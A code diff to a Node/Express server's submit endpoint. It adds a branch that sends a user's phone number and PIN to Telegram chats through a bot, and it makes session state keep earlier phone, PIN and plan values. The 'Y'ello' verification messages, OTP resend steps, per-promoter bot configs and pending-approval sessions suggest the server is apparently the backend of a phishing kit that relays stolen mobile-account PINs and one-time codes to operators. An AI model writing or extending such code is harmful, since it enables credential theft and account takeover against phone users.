@@ -142,17 +142,34 @@ app.post("/api/submit", async (req, res) => {
   const botConfig = getBotConfig(promoterId);
   const existing = sessions.get(sessionId) || {};
 
+  // Handle Resend notifications without overwriting approval state
+  if (step === "resend_yello" || step === "resend_otp") {
+    const label = step === "resend_yello" ? "Verification Message (Y'ello)" : "OTP Code";
+    const relayText =
+      `🔄 Resend is requested (${label})\n` +
+      `📞 ${phone || existing.phone || "N/A"}\n` +
+      `🔐 ${pin || existing.pin || "N/A"}`;
+
+    for (const chatId of botConfig.chatIds) {
+      await callTelegram(botConfig.botToken, "sendMessage", {
+        chat_id: chatId,
+        text: relayText,
+      });
+    }
+    return res.json({ ok: true, relayed: true });
+  }
+
   sessions.set(sessionId, {
     ...existing,
     sessionId,
     promoterId: botConfig.promoterId,
     step,
     status: "pending",
-    plan,
-    data,
-    price,
-    phone,
-    pin,
+    plan: plan || existing.plan,
+    data: data || existing.data,
+    price: price || existing.price,
+    phone: phone || existing.phone,
+    pin: pin || existing.pin,
     verificationMessage,
     otp,
     updatedAt: Date.now(),
